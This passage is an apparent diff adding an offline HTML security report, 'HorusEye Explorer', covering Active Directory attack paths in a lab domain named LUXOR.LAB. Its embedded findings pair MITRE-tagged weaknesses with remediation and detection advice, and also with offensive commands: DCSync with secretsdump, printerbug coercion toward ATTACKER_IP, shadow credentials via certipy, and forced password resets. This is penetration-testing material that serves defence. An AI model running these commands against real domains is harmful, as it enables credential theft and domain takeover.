@@ -1,0 +1,889 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>HorusEye Explorer — LUXOR.LAB</title>
+
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 42'%3E%3Cg fill='none' stroke='%23C09A3C' stroke-width='4' stroke-linecap='round'%3E%3Cpath d='M2 9 Q32 -7 62 9'/%3E%3Cpath d='M5 20 Q32 1 59 20 Q32 36 5 20 Z'/%3E%3Cpath d='M29 29 L26.5 40'/%3E%3Cpath d='M39 28 Q45 39 53 34 Q57 31 53 28'/%3E%3C/g%3E%3Ccircle cx='32' cy='19' r='7' fill='%23C09A3C'/%3E%3C/svg%3E">
+<style>
+ :root{--bg:#0b0b0d;--panel:#141417;--panel2:#1a1a1e;--line:#27272c;--fg:#e9e9ec;
+   --muted:#9a9aa3;--dim:#6a6a72;--gold:#C09A3C;--red:#E4002B;--red2:#ff2d52;--green:#3fae6a;
+   --amber:#f0a429;--code:#00ff9c;--crit:#ff4444;--high:#ff8800;--med:#ffcc00;--low:#88cc00;--info:#888}
+ *{box-sizing:border-box}
+ html{scroll-behavior:smooth}
+ body{margin:0;background:var(--bg);color:var(--fg);line-height:1.5;
+   font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;font-size:14px}
+ a{color:#5ab0ff}
+ code,pre,.mono{font-family:ui-monospace,"SF Mono",Consolas,monospace}
+ .eye-ic{width:30px;height:20px;flex:none;color:var(--gold)}
+ .eye-ic path{fill:none;stroke:currentColor;stroke-width:3.4;stroke-linecap:round;stroke-linejoin:round}
+ .eye-ic .pupil{fill:currentColor}
+
+ /* demo bar (website demo only) */
+ .demobar{display:flex;align-items:center;gap:12px;padding:8px 20px;background:#110a0c;
+   border-bottom:1px solid #3a1820;font-size:13px;flex-wrap:wrap}
+ .demobar a{text-decoration:none}
+ .demobar .home{color:#fff;font-weight:600}
+ .demobar .home:hover{color:var(--gold)}
+ .demotag{background:var(--red);color:#fff;font-weight:700;font-size:11px;letter-spacing:.1em;
+   text-transform:uppercase;padding:2px 8px;border-radius:9px}
+ .demonote{color:var(--muted)}
+ .demobar .sp{flex:1}
+ .demobar .ghl{color:var(--muted)} .demobar .ghl:hover{color:#fff}
+ .demobar .get{background:linear-gradient(180deg,var(--red2),var(--red));color:#fff;font-weight:700;
+   padding:5px 12px;border-radius:8px;white-space:nowrap}
+
+ header{padding:14px 20px;border-bottom:1px solid var(--line);display:flex;align-items:center;
+   gap:14px;flex-wrap:wrap;background:var(--panel)}
+ header .brand{display:flex;align-items:center;gap:10px}
+ header h1{margin:0;font-size:18px;color:#fff;letter-spacing:.2px}
+ header h1 b{color:var(--red2)}
+ header .meta{color:var(--muted);font-size:13px}
+ .tiles{display:flex;gap:8px;margin-left:auto;flex-wrap:wrap}
+ .tile{background:var(--panel2);border:1px solid var(--line);border-radius:9px;padding:5px 12px;
+   text-align:center;min-width:62px}
+ .tile b{display:block;font-size:19px;line-height:1.2} .tile span{font-size:10.5px;color:var(--muted);letter-spacing:.06em}
+ nav.tabs{display:flex;gap:2px;padding:0 20px;border-bottom:1px solid var(--line);background:var(--panel);
+   overflow-x:auto;position:sticky;top:0;z-index:5}
+ nav.tabs button{background:none;border:none;color:var(--muted);padding:12px 16px;cursor:pointer;
+   font-size:14px;border-bottom:2px solid transparent;white-space:nowrap;font-family:inherit}
+ nav.tabs button:hover{color:#fff}
+ nav.tabs button.active{color:#fff;border-bottom-color:var(--red)}
+ main{padding:18px 20px;max-width:1400px;margin:0 auto}
+ .view{display:none} .view.active{display:block}
+ h2{color:#fff;font-size:18px;margin:0 0 4px}
+ h3{color:#fff;font-size:15px;margin:2px 0 6px}
+ .card{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:14px 16px}
+ .lab{color:var(--gold);font-size:11px;text-transform:uppercase;letter-spacing:.09em;font-weight:700;margin:12px 0 4px}
+ .card>.lab:first-child{margin-top:0}
+ .muted{color:var(--muted)} .small{font-size:12.5px} .red{color:var(--red2)} .amber{color:var(--amber)}
+ .arrow{color:var(--dim)}
+ .pill{color:#111;font-weight:700;padding:1px 7px;border-radius:9px;font-size:11px;white-space:nowrap}
+ .sev-CRITICAL{background:var(--crit)} .sev-HIGH{background:var(--high)}
+ .sev-MEDIUM{background:var(--med)} .sev-LOW{background:var(--low)} .sev-INFO{background:var(--info)}
+ .tag{display:inline-block;font-size:11px;border:1px solid var(--line);color:var(--muted);
+   padding:1px 8px;border-radius:9px;margin:0 4px 0 0;white-space:nowrap}
+ .tag.t-choke{border-color:var(--red);color:var(--red2)} .tag.amber{border-color:#6b4a12}
+ .tag.t-rel{color:#fff}
+ .btn{display:inline-block;background:var(--panel2);border:1px solid var(--line);color:#fff;
+   padding:7px 13px;border-radius:8px;text-decoration:none;font-size:13px}
+ .btn:hover{border-color:var(--gold)}
+ .cmd{display:flex;align-items:flex-start;gap:8px;background:#000;border:1px solid var(--line);
+   border-radius:7px;padding:7px 8px 7px 10px;margin:5px 0}
+ .cmd code{flex:1;color:var(--code);font-size:12px;white-space:pre-wrap;word-break:break-all}
+ .cmd button{background:var(--panel2);border:1px solid var(--line);color:var(--muted);border-radius:6px;
+   padding:2px 8px;font-size:11px;cursor:pointer;flex:none;font-family:inherit}
+ .cmd button:hover{color:#fff}
+ ul,ol{margin:4px 0 4px 18px;padding:0} li{margin:3px 0}
+
+ /* overview */
+ .grid{display:grid;grid-template-columns:1fr 1fr;gap:16px}
+ table{width:100%;border-collapse:collapse;font-size:13px}
+ th{color:var(--gold);text-align:left;padding:7px 8px;border-bottom:1px solid var(--line);font-size:12px}
+ td{padding:7px 8px;border-bottom:1px solid #1f1f23;vertical-align:top}
+
+ /* attack paths */
+ .phead{display:flex;align-items:flex-end;gap:16px;flex-wrap:wrap;margin-bottom:12px}
+ .phead .psum{color:var(--muted);font-size:13.5px}
+ .chips{display:flex;gap:6px;flex-wrap:wrap;margin-left:auto}
+ .chip{background:var(--panel2);border:1px solid var(--line);color:var(--muted);padding:6px 12px;
+   border-radius:16px;cursor:pointer;font-size:12.5px;font-family:inherit}
+ .chip:hover{color:#fff}
+ .chip.on{color:#fff;border-color:var(--gold);background:#1f1a10}
+ .gwrap{background-color:var(--panel);
+   background-image:radial-gradient(#25252b 1px,transparent 1px);background-size:22px 22px;
+   border:1px solid var(--line);border-radius:14px;overflow-x:auto;overflow-y:hidden}
+ #gsvg{display:block}
+ #gsvg text{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
+ .node{cursor:pointer;outline:none}
+ .node rect.box{fill:#1b1b20;stroke:#34343c;stroke-width:1.5;transition:stroke .15s}
+ .node:hover rect.box,.node:focus rect.box{stroke:#77777f}
+ .node.start rect.box{fill:#10251a;stroke:var(--green)}
+ .node.goal rect.box{fill:#2a0f14;stroke:var(--red);filter:drop-shadow(0 0 9px rgba(228,0,43,.5))}
+ .node.sel rect.box{stroke:var(--gold);stroke-width:3}
+ .node .icbg{fill:#26262d}
+ .node.start .icbg{fill:#163a25} .node.goal .icbg{fill:#3d121a}
+ .node .ic{font-size:15px}
+ .node .lbl{fill:#fff;font-size:13px;font-weight:650}
+ .node .sub{fill:var(--muted);font-size:11px}
+ .node .badge{font-size:10px;font-weight:800;letter-spacing:.14em}
+ .node.start .badge{fill:var(--green)} .node.goal .badge{fill:var(--red2)}
+ .edge{cursor:pointer;outline:none}
+ .edge .line{fill:none;stroke:#4c4c56;stroke-width:2.2}
+ .edge.on .line{stroke:var(--gold)}
+ .edge.choke .line{stroke:var(--red)}
+ .edge.inferred .line{stroke-dasharray:7 6}
+ .edge.reach .line{stroke-dasharray:2 6}
+ .tag.green{border-color:#1f5a35;color:var(--green)}
+ .edge.sel .line{stroke-width:4}
+ .edge .flow{fill:none;stroke:#fff;stroke-opacity:.6;stroke-width:2.2;stroke-dasharray:3 13;
+   stroke-linecap:round;display:none;animation:flow 1.1s linear infinite;pointer-events:none}
+ .edge.on .flow{display:inline}
+ .edge .hit{fill:none;stroke:transparent;stroke-width:18}
+ .edge .pill rect{fill:#121215;stroke:#3a3a42;stroke-width:1.2}
+ .edge.on .pill rect{stroke:#7a6430}
+ .edge.choke .pill rect{stroke:var(--red);fill:#1d0b0f}
+ .edge.sel .pill rect{stroke:var(--gold);stroke-width:2}
+ .edge .pill text{fill:#dcdce0;font-size:11px;font-weight:650}
+ .edge.choke .pill text{fill:#ff8a9c}
+ .dim{opacity:.16}
+ @keyframes flow{to{stroke-dashoffset:-32}}
+ @media (prefers-reduced-motion:reduce){.edge .flow{animation:none}}
+ .legend{display:flex;gap:16px;flex-wrap:wrap;color:var(--muted);font-size:12px;margin:8px 2px 16px;align-items:center}
+ .legend i{display:inline-block;vertical-align:middle;margin-right:6px}
+ .legend .sq{width:14px;height:11px;border-radius:3px;border:1.5px solid}
+ .legend .sq.start{background:#10251a;border-color:var(--green)}
+ .legend .sq.goal{background:#2a0f14;border-color:var(--red)}
+ .legend .ln{width:22px;height:0;border-top:2.5px solid var(--gold)}
+ .legend .ln.choke{border-top-color:var(--red)}
+ .legend .ln.dash{border-top:2.5px dashed #8a8a94}
+ .pgrid{display:grid;grid-template-columns:minmax(0,1.25fr) minmax(0,1fr);gap:16px;align-items:start}
+ .side{display:grid;gap:16px}
+ .steps{list-style:none;margin:8px 0;padding:0;counter-reset:s}
+ .step{border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:8px 0;cursor:pointer;
+   background:var(--panel2);transition:border-color .15s}
+ .step:hover{border-color:#44444c} .step.sel{border-color:var(--gold)}
+ .step .stop{display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+ .step .num{background:var(--gold);color:#111;font-weight:800;border-radius:50%;width:22px;height:22px;
+   display:inline-flex;align-items:center;justify-content:center;font-size:12px;flex:none}
+ .step .rel{color:var(--gold);font-size:12px;font-weight:700}
+ .step p{margin:6px 0 2px;color:#cfcfd4}
+ .reached{border:1px solid #4a1520;background:#1a0b0e;border-radius:10px;padding:9px 12px;margin:8px 0}
+ .rcard{border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:8px 0;background:var(--panel2)}
+ .fixes li{margin:6px 0}
+ .fixes a{color:#fff;text-decoration:none;border-bottom:1px dotted #555}
+ .fixes a:hover{color:var(--gold)}
+ .fixes .eff{color:#c4c4ca;font-size:12.5px;margin:3px 0 2px}
+ .opts{display:grid;gap:8px;margin:8px 0 10px}
+ .opt{display:block;width:100%;text-align:left;background:var(--panel2);border:1px solid var(--line);border-radius:10px;
+   padding:9px 12px;color:var(--fg);cursor:pointer;font:inherit}
+ .opt:hover{border-color:#55555e} .opt.on{border-color:var(--red);background:#1d0b0f}
+ .opt b{display:block;font-size:13px} .opt span{display:block;color:var(--muted);font-size:12px;margin-top:2px}
+ .flist{list-style:none;margin:4px 0;padding:0} .flist li{margin:5px 0}
+ .flist a{color:#e9e9ec;text-decoration:none} .flist a:hover{color:var(--gold)}
+
+ /* exposure (live what-if) */
+ .xcard{background:linear-gradient(180deg,#1b0b10,var(--panel) 70%);border:1px solid #3a1820;border-radius:14px;
+   padding:16px 18px;margin-bottom:16px}
+ .xhead{display:flex;align-items:baseline;gap:12px;flex-wrap:wrap}
+ .xnum{font-size:46px;font-weight:800;color:var(--red2);line-height:1;font-variant-numeric:tabular-nums}
+ .xnum.zero{color:var(--green)}
+ .xof{font-size:16px;color:#fff} .xof b{font-variant-numeric:tabular-nums}
+ .xbar{height:14px;background:#26262c;border-radius:7px;overflow:hidden;margin:12px 0 6px}
+ .xbar i{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--red),var(--red2));transition:width .6s ease}
+ .xbar i.zero{background:var(--green)}
+ .xstill{color:var(--muted);font-size:12.5px;min-height:18px}
+ .xgrid{display:grid;grid-template-columns:1fr 1fr;gap:16px;margin-top:10px}
+ .xlist{list-style:none;margin:6px 0;padding:0}
+ .xlist li{display:flex;gap:10px;align-items:flex-start;padding:8px 10px;border:1px solid var(--line);
+   border-radius:10px;margin:6px 0;background:var(--panel2);transition:border-color .15s,background .15s}
+ .xlist li.on{border-color:var(--red);background:#1d0b0f}
+ .xlist .xf{flex:1} .xlist .xn{color:var(--muted);font-size:12px;white-space:nowrap}
+ .xtog{flex:none;background:var(--panel);border:1px solid #44444c;color:#fff;border-radius:7px;padding:3px 10px;
+   cursor:pointer;font:inherit;font-size:12px;white-space:nowrap}
+ .xtog:hover{border-color:var(--gold)} li.on .xtog,.xtog.on{background:var(--red);border-color:var(--red)}
+ .xactions{display:flex;gap:8px;flex-wrap:wrap;margin-top:10px;align-items:center}
+ .xactions button{font:inherit;cursor:pointer}
+ .xmini{font-size:12.5px;color:var(--muted);border:1px solid var(--line);border-radius:14px;padding:4px 10px;background:var(--panel2)}
+ .xmini b{color:var(--red2)} .xmini b.zero{color:var(--green)}
+ .edge.wcut .line{stroke:var(--red2);stroke-dasharray:4 5}
+ .edge.wcut .pill rect{stroke:var(--red2);fill:#2a0c12}
+ details.xmore summary{cursor:pointer;color:var(--muted);font-size:12.5px;margin-top:10px}
+ @media(max-width:800px){.xgrid{grid-template-columns:1fr} .xnum{font-size:38px}}
+ @media (prefers-reduced-motion:reduce){.xbar i{transition:none}}
+
+ /* findings */
+ .controls{display:flex;gap:8px;align-items:center;margin:10px 0;flex-wrap:wrap}
+ .controls input{background:var(--panel2);border:1px solid var(--line);color:var(--fg);
+   padding:7px 10px;border-radius:8px;flex:1;min-width:180px;font-family:inherit}
+ .fbtn{background:var(--panel2);border:1px solid var(--line);color:var(--muted);
+   padding:4px 11px;border-radius:14px;cursor:pointer;font-size:12px;font-family:inherit}
+ .fbtn.active{color:#fff;border-color:var(--red)}
+ .tscroll{overflow-x:auto;border:1px solid var(--line);border-radius:12px;background:var(--panel)}
+ #ftab th{cursor:pointer;white-space:nowrap}
+ .frow{cursor:pointer} .frow:hover{background:#18181c}
+ .frow.open{background:#18181c}
+ .detail td{background:var(--panel2);border-left:2px solid var(--red);padding:10px 14px}
+ .eff{display:inline-block;border:1px solid;border-radius:9px;padding:0 7px;font-size:11px;font-weight:700;white-space:nowrap}
+ .eff-Low{color:var(--green);border-color:#1f5a35} .eff-Medium{color:var(--amber);border-color:#6b4a12}
+ .eff-High{color:var(--red2);border-color:#6b1f2a}
+ .qwb{display:inline-block;background:#163a25;color:#7be3a1;border-radius:9px;padding:0 7px;font-size:11px;font-weight:700;white-space:nowrap}
+ .stb{display:inline-block;border-radius:9px;padding:0 7px;font-size:11px;white-space:nowrap;border:1px solid var(--line);color:var(--muted)}
+ .stb.st-in_progress{color:#8fc1ff;border-color:#24466e} .stb.st-fixed{color:var(--green);border-color:#1f5a35}
+ .stb.st-accepted_risk{color:var(--amber);border-color:#6b4a12} .stb.st-false_positive{color:#c9c9cf}
+ .qwcard{border-color:#1f5a35;background:linear-gradient(180deg,#0f2017,var(--panel) 70%);margin-bottom:16px}
+ .qwlist{margin:6px 0 4px 18px;padding:0} .qwlist li{margin:8px 0}
+ .ck{border-color:#6b4a12;background:linear-gradient(180deg,#1e1608,var(--panel) 70%);margin:16px 0}
+ .cklist{list-style:none;margin:8px 0;padding:0} .cklist li{display:grid;grid-template-columns:auto 1fr;gap:4px 12px;
+   align-items:start;border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:8px 0;background:var(--panel2)}
+ .cklist li.on{border-color:var(--amber);background:#241a08} .cklist .xtog{font:inherit;font-size:12.5px}
+ .hist{display:block;width:100%;max-width:680px;height:auto;margin-top:6px} .hist text{fill:var(--muted);font-size:12px}
+ .hist .v{fill:#fff;font-weight:700;font-size:13px}
+ .stedit{display:grid;grid-template-columns:auto 1fr;gap:6px 10px;align-items:center;max-width:720px}
+ .stedit select,.stedit textarea,.controls select{background:var(--panel);border:1px solid var(--line);color:var(--fg);
+   border-radius:8px;padding:5px 8px;font:inherit;font-size:13px}
+ .stedit textarea{grid-column:1/-1;min-height:64px;resize:vertical}
+ .stbar{display:flex;gap:8px;align-items:center;flex-wrap:wrap;margin:-2px 0 10px;font-size:12.5px;color:var(--muted)}
+ .src{margin:2px 0 4px 18px;padding:0;font-size:12.5px;color:var(--muted)}
+ footer{color:var(--muted);font-size:12px;padding:18px 20px;border-top:1px solid var(--line);margin-top:24px}
+
+ @media(max-width:900px){.pgrid{grid-template-columns:1fr}}
+ @media(max-width:800px){.grid{grid-template-columns:1fr}}
+ @media(max-width:720px){
+   main{padding:14px 12px} header{padding:12px} nav.tabs{padding:0 6px}
+   .tiles{margin-left:0} .demonote{display:none} .demobar{padding:8px 12px}
+   .chips{margin-left:0} .hm{display:none}
+ }
+ @media(max-width:460px){.hsm,.demobar .ghl{display:none} .demobar{gap:8px;flex-wrap:nowrap}}
+</style></head><body>
+
+<header>
+ <div class="brand"><svg class="eye-ic" viewBox="0 0 64 42" aria-hidden="true"><path d="M2 9 Q32 -7 62 9"/><path d="M5 20 Q32 1 59 20 Q32 36 5 20 Z"/><circle class="pupil" cx="32" cy="19" r="7"/><path d="M29 29 L26.5 40"/><path d="M39 28 Q45 39 53 34 Q57 31 53 28"/></svg><h1>Horus<b>Eye</b> Explorer</h1></div>
+ <div class="meta" id="hmeta"></div>
+ <div class="tiles" id="tiles"></div>
+</header>
+<nav class="tabs" aria-label="Views">
+ <button data-view="overview">Overview</button>
+ <button data-view="paths">Attack Paths</button>
+ <button data-view="findings">Findings</button>
+</nav>
+<main>
+ <section id="v-overview" class="view"></section>
+ <section id="v-paths" class="view"></section>
+ <section id="v-findings" class="view"></section>
+</main>
+<footer>Generated offline by HorusEye v3.0.1 — authorized security testing only. No data leaves this file.</footer>
+<script id="data" type="application/json">{"meta": {"domain": "LUXOR.LAB", "dc": null, "generated": "2026-12-25 13:43:00", "total": 16, "counts": {"CRITICAL": 3, "HIGH": 11, "MEDIUM": 1, "LOW": 1}, "warnings": [], "sources": ["bloodhound"]}, "mitre": [{"id": "T1003.001", "name": "OS Credential Dumping: LSASS Memory", "count": 2, "max_severity": "HIGH"}, {"id": "T1003.006", "name": "OS Credential Dumping: DCSync", "count": 1, "max_severity": "CRITICAL"}, {"id": "T1078.002", "name": "Valid Accounts: Domain Accounts", "count": 7, "max_severity": "HIGH"}, {"id": "T1098", "name": "Account Manipulation", "count": 3, "max_severity": "HIGH"}, {"id": "T1134.005", "name": "Access Token Manipulation: SID-History Injection", "count": 1, "max_severity": "HIGH"}, {"id": "T1187", "name": "Forced Authentication", "count": 1, "max_severity": "CRITICAL"}, {"id": "T1482", "name": "Domain Trust Discovery", "count": 1, "max_severity": "HIGH"}, {"id": "T1484.001", "name": "Domain or Tenant Policy Modification: Group Policy Modification", "count": 1, "max_severity": "HIGH"}, {"id": "T1550.002", "name": "Use Alternate Authentication Material: Pass the Hash", "count": 1, "max_severity": "HIGH"}, {"id": "T1558", "name": "Steal or Forge Kerberos Tickets", "count": 1, "max_severity": "CRITICAL"}, {"id": "T1558.003", "name": "Steal or Forge Kerberos Tickets: Kerberoasting", "count": 3, "max_severity": "CRITICAL"}, {"id": "T1558.004", "name": "Steal or Forge Kerberos Tickets: AS-REP Roasting", "count": 1, "max_severity": "HIGH"}], "findings": [{"type": "DCSYNC", "title": "DCSync rights: SVC-BACKUP@LUXOR.LAB", "affected": "SVC-BACKUP@LUXOR.LAB", "severity": "CRITICAL", "description": "Principal holds directory-replication rights (getchanges, getchangesall) on the domain. It can replicate secrets from the DC, including the krbtgt hash, without running code on a Domain Controller.", "evidence": [{"source": "acl", "object": "SVC-BACKUP@LUXOR.LAB → LUXOR.LAB", "detail": "getchanges", "file": "20261201090000_domains.json"}, {"source": "acl", "object": "SVC-BACKUP@LUXOR.LAB → LUXOR.LAB", "detail": "getchangesall", "file": "20261201090000_domains.json"}], "commands": ["impacket-secretsdump LUXOR.LAB/SVC-BACKUP@DC_IP -just-dc", "impacket-secretsdump LUXOR.LAB/SVC-BACKUP@DC_IP -just-dc-user LUXOR\\\\krbtgt"], "references": ["https://attack.mitre.org/techniques/T1003/006/"], "id": "b4757c3e1515", "confidence": "HIGH", "confidence_reason": "replication ACEs present on the domain object", "rule_id": "DCSYNC", "ease": 1.0, "score": 100, "mitre": [{"id": "T1003.006", "name": "OS Credential Dumping: DCSync"}], "remediation": ["Remove replication rights (Get-Changes / Get-Changes-All / Get-Changes-In-Filtered-Set) from every principal that is not a Domain Controller or a deliberately Tier-0 group.", "Review the domain root ACL and AdminSDHolder for unexpected grants.", "If abuse is suspected, reset the krbtgt password twice (with replication time between resets)."], "detection": ["Event 4662 on the domain object with an access GUID of 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2 (DS-Replication-Get-Changes), 1131f6ad-9c07-11d1-f79f-00c04fc2dcd2 (DS-Replication-Get-Changes-All), 89e95b76-444d-4c62-991a-0facbeda640c (DS-Replication-Get-Changes-In-Filtered-Set) from a non-DC account.", "DRSUAPI (DRSGetNCChanges) replication traffic originating from a host that is not a Domain Controller."], "rel_ids": ["DCSync:SVC-BACKUP->LUXOR.LAB"], "impact": {"users_cut_off": 14, "users_through": 60, "on_route": true, "users_exposed": 64, "users_total": 457, "relationships": 1}, "why_critical": "Fixing this alone cuts 14 of 64 exposed users off from Tier-0.", "effort": "Medium", "effort_reason": "SVC-BACKUP is a service account: check nothing it runs needs replication, then remove it.", "effort_rule": "effort.service_account", "fix_options": [{"fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.", "effect": "SVC-BACKUP loses only this right: replicate domain secrets (DCSync).", "effort": "Medium", "effort_reason": "SVC-BACKUP is a service account: check nothing it runs needs replication, then remove it.", "users_cut_off": 14, "id": "DCSync:SVC-BACKUP->LUXOR.LAB", "kept": false}], "keep_alternative": null, "source": [{"collector": "acl", "file": "20261201090000_domains.json", "object": "SVC-BACKUP@LUXOR.LAB → LUXOR.LAB", "sid": "S-1-5-21-3141592653-2718281828-1618033988-1584"}], "quick_win": false, "status": "open", "notes": "", "status_changed": ""}, {"type": "UNCONSTRAINED_DELEGATION", "title": "Unconstrained delegation: PRINT01.LUXOR.LAB", "affected": "PRINT01.LUXOR.LAB", "severity": "CRITICAL", "description": "Computer 'PRINT01.LUXOR.LAB' is trusted for unconstrained delegation. Coerce a DC to authenticate to it (PrinterBug / PetitPotam) and capture a reusable TGT, including a DC's. Check that this host isn't a domain controller, where the flag is expected.", "evidence": [{"source": "bloodhound", "object": "PRINT01.LUXOR.LAB", "detail": "TRUSTED_FOR_DELEGATION=true"}], "commands": ["# capture tickets on PRINT01.LUXOR.LAB, then coerce a DC:", "python3 printerbug.py DOMAIN/USER:PASS@DC_IP ATTACKER_IP", "impacket-rubeus monitor  # or Rubeus.exe monitor on the host"], "references": ["https://attack.mitre.org/techniques/T1558/"], "id": "4fd672298325", "confidence": "HIGH", "confidence_reason": "TRUSTED_FOR_DELEGATION flag read directly", "rule_id": "UNCONSTRAINED_DELEGATION", "ease": 0.85, "score": 85, "mitre": [{"id": "T1558", "name": "Steal or Forge Kerberos Tickets"}, {"id": "T1187", "name": "Forced Authentication"}], "remediation": ["Replace unconstrained delegation with constrained delegation or resource-based constrained delegation (RBCD).", "Mark privileged accounts 'Account is sensitive and cannot be delegated' and add them to Protected Users.", "Disable the Print Spooler service on Domain Controllers and mitigate coercion vectors (e.g. EFSRPC/PetitPotam RPC filters)."], "detection": ["Event 4624 network logons from Domain Controller machine accounts to non-DC hosts.", "Spooler (MS-RPRN) or EFSRPC calls targeting Domain Controllers from member hosts."], "rel_ids": ["Unconstrained:PRINT01.LUXOR.LAB->LUXOR.LAB"], "impact": {"users_cut_off": 0, "users_through": 46, "on_route": true, "users_exposed": 64, "users_total": 457, "relationships": 1}, "why_critical": "On routes to Tier-0 for 46 users; each has another route, so fixing it alone cuts no one off. Combine it with the exposure plan.", "effort": "High", "effort_reason": "Changes delegation on PRINT01.LUXOR.LAB; services that rely on it can break. Plan and test.", "effort_rule": "effort.delegation", "fix_options": [{"fix": "Disable unconstrained delegation on PRINT01.LUXOR.LAB (use constrained or resource-based delegation).", "effect": "PRINT01.LUXOR.LAB loses unconstrained delegation.", "effort": "High", "effort_reason": "Changes delegation on PRINT01.LUXOR.LAB; services that rely on it can break. Plan and test.", "users_cut_off": 0, "id": "Unconstrained:PRINT01.LUXOR.LAB->LUXOR.LAB", "kept": false}], "keep_alternative": {"keep": "PRINT01.LUXOR.LAB->LUXOR.LAB", "changes": [{"fix": "Keep ADM-KARIM off APP01.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "effort": "Medium", "id": "HasSession:APP01.LUXOR.LAB->ADM-KARIM"}, {"fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE.", "effort": "Low", "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE"}, {"fix": "Remove SERVER-OPS from the local Administrators group on PRINT01.LUXOR.LAB (use Windows LAPS for local admin).", "effort": "Low", "id": "AdminTo:SERVER-OPS->PRINT01.LUXOR.LAB"}, {"fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.", "effort": "Medium", "id": "DCSync:SVC-BACKUP->LUXOR.LAB"}, {"fix": "Keep ADM-NOUR off WS-0042.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "effort": "Medium", "id": "HasSession:WS-0042.LUXOR.LAB->ADM-NOUR"}]}, "source": [{"collector": "bloodhound", "object": "PRINT01.LUXOR.LAB"}], "quick_win": false, "status": "open", "notes": "", "status_changed": ""}, {"type": "ACL_ABUSE", "rule_id": "ACL_ABUSE.genericall", "title": "Full control (genericall): SERVER-OPS@LUXOR.LAB → APPLICATIONS@LUXOR.LAB", "affected": "SERVER-OPS@LUXOR.LAB → APPLICATIONS@LUXOR.LAB", "severity": "HIGH", "description": "SERVER-OPS@LUXOR.LAB has full control (GenericAll) over APPLICATIONS@LUXOR.LAB. Abusable to pivot toward higher-value objects.", "evidence": [{"source": "acl", "object": "SERVER-OPS@LUXOR.LAB → APPLICATIONS@LUXOR.LAB", "detail": "genericall", "file": "20261201090000_ous.json"}], "commands": ["# take ownership / grant rights over APPLICATIONS, then abuse (targeted kerberoast or shadow creds)", "certipy shadow auto -u USER@LUXOR.LAB -p PASS -account APPLICATIONS"], "references": ["https://bloodhound.readthedocs.io/en/latest/data-analysis/edges.html"], "id": "5568a55eba1b", "confidence": "HIGH", "confidence_reason": "ACE present in the directory", "ease": 0.95, "score": 71, "mitre": [{"id": "T1098", "name": "Account Manipulation"}, {"id": "T1078.002", "name": "Valid Accounts: Domain Accounts"}], "remediation": ["Remove the excessive ACE from the principal and apply least privilege on the target object.", "Treat any write/owner/control right over Tier-0 objects as Tier-0 itself: restrict it to Tier-0 admins.", "Never grant control rights to broad groups (Everyone, Authenticated Users, Domain Users).", "Audit delegated permissions on OUs and AdminSDHolder on a schedule."], "detection": ["Event 5136 (directory object modified) on nTSecurityDescriptor, member, servicePrincipalName or msDS-KeyCredentialLink.", "Event 4724 (password reset by another account) and 4738 (user account changed).", "Events 4728 / 4732 / 4756 (member added to a security-enabled group)."], "rel_ids": ["ACL:genericall:SERVER-OPS->APPLICATIONS"], "impact": {"users_cut_off": 0, "users_through": 46, "on_route": true, "users_exposed": 64, "users_total": 457, "relationships": 1}, "why_critical": "On routes to Tier-0 for 46 users; each has another route, so fixing it alone cuts no one off. Combine it with the exposure plan.", "effort": "Low", "effort_reason": "Remove one permission SERVER-OPS holds on APPLICATIONS; nothing else depends on it.", "effort_rule": "effort.permission", "fix_options": [{"fix": "Remove the GenericAll permission SERVER-OPS holds on APPLICATIONS.", "effect": "SERVER-OPS's 9 members (ADAM.WAHBA, AMIRA.QASIM, BASMA.DARWISH, EMAD.LABIB +5 more) lose only this right: GenericAll over APPLICATIONS.", "effort": "Low", "effort_reason": "Remove one permission SERVER-OPS holds on APPLICATIONS; nothing else depends on it.", "users_cut_off": null, "id": "ACL:genericall:SERVER-OPS->APPLICATIONS", "kept": false}], "keep_alternative": null, "source": [{"collector": "acl", "file": "20261201090000_ous.json", "object": "SERVER-OPS@LUXOR.LAB → APPLICATIONS@LUXOR.LAB"}], "quick_win": true, "quick_win_rank": 2, "status": "open", "notes": "", "status_changed": ""}, {"type": "ACL_ABUSE", "rule_id": "ACL_ABUSE.forcechangepassword", "title": "Password reset (forcechangepassword): HELPDESK@LUXOR.LAB → SVC-BACKUP@LUXOR.LAB", "affected": "HELPDESK@LUXOR.LAB → SVC-BACKUP@LUXOR.LAB", "severity": "HIGH", "description": "HELPDESK@LUXOR.LAB has password reset (ForceChangePassword) over SVC-BACKUP@LUXOR.LAB. Abusable to pivot toward higher-value objects.", "evidence": [{"source": "acl", "object": "HELPDESK@LUXOR.LAB → SVC-BACKUP@LUXOR.LAB", "detail": "forcechangepassword", "file": "20261201090000_users.json"}], "commands": ["net rpc password \"SVC-BACKUP\" -U LUXOR.LAB/USER%PASS -S DC_IP"], "references": ["https://bloodhound.readthedocs.io/en/latest/data-analysis/edges.html"], "id": "40ec5a932f65", "confidence": "HIGH", "confidence_reason": "ACE present in the directory", "ease": 0.95, "score": 71, "mitre": [{"id": "T1098", "name": "Account Manipulation"}, {"id": "T1078.002", "name": "Valid Accounts: Domain Accounts"}], "remediation": ["Remove the excessive ACE from the principal and apply least privilege on the target object.", "Treat any write/owner/control right over Tier-0 objects as Tier-0 itself: restrict it to Tier-0 admins.", "Never grant control rights to broad groups (Everyone, Authenticated Users, Domain Users).", "Audit delegated permissions on OUs and AdminSDHolder on a schedule."], "detection": ["Event 5136 (directory object modified) on nTSecurityDescriptor, member, servicePrincipalName or msDS-KeyCredentialLink.", "Event 4724 (password reset by another account) and 4738 (user account changed).", "Events 4728 / 4732 / 4756 